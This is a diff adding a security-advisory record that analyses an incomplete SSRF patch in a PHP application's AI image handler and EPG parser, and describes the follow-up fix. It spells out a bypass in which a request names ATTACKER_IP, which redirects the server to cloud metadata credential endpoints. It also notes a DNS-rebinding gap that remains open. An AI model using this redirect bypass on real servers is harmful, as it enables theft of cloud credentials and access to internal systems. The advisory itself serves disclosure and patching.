@@ -1,0 +1,16 @@
+{
+  "id": "GHSA-2hch-c97c-g99x",
+  "summary": "The first patch only checks the URL the user submits. In receiveAsync.json.php the fetch then uses plain file_get_contents(), which follows HTTP redirects by default, so a 302 can send it to an internal address. The second patch switches this caller, and EpgParser, to url_get_contents(). That function sets follow_location=0 and runs isSSRFSafeURL() again on every redirect hop. The EpgParser check isn't in the first patch's diff; it was added later with the same flaw, and I include it because the second patch fixes it the same way. The second patch does not fix the DNS-rebinding issue from the report: callers still discard $resolvedIP, and url_get_contents() does its own DNS lookup. So that issue is not listed as a closed gap.",
+  "bypass_reasons": [
+    {
+      "check": "plugin/AI/receiveAsync.json.php, AI::$typeImage branch: isSSRFSafeURL($imageUrl) checks only the URL as submitted, then the code calls file_get_contents($imageUrl) without a stream context, so PHP follows redirects (follow_location=1 by default)",
+      "bypass": "An authenticated user with a valid AI token posts type=image&response[data][0][url]=http://ATTACKER_IP/redir. The attacker's server resolves to a public address, so the check passes, and it answers with 302 Location: http://169.254.169.254/latest/meta-data/iam/security-credentials/ (or an address on localhost or the internal network). file_get_contents follows the redirect without checking it again. The server reads cloud metadata or internal content, and Video::saveImageInVideoLib saves it as a video image the attacker can retrieve.",
+      "fixed_by": "plugin/AI/receiveAsync.json.php: the isSSRFSafeURL() + file_get_contents() pair is replaced with url_get_contents($imageUrl). That function checks the first URL, turns off automatic redirects (follow_location=0), and runs isSSRFSafeURL() on each Location hop. It returns false if any hop is blocked."
+    },
+    {
+      "check": "objects/EpgParser.php, URL fetch method: isSSRFSafeURL($this->url) checks only the first EPG URL, then the code calls @file_get_contents($this->url), which follows redirects",
+      "bypass": "A user submits an EPG URL on an attacker-controlled public host that returns a 302 to an internal or metadata address such as http://169.254.169.254/ or http://127.0.0.1:port/. The check passes, the redirect is followed, and the server fetches and processes the internal resource.",
+      "fixed_by": "objects/EpgParser.php: the isSSRFSafeURL() check and file_get_contents() call are replaced with url_get_contents($this->url), which checks every redirect hop with follow_location=0. It throws if the result is false and makes the $http_response_header check safer."
+    }
+  ]
+}
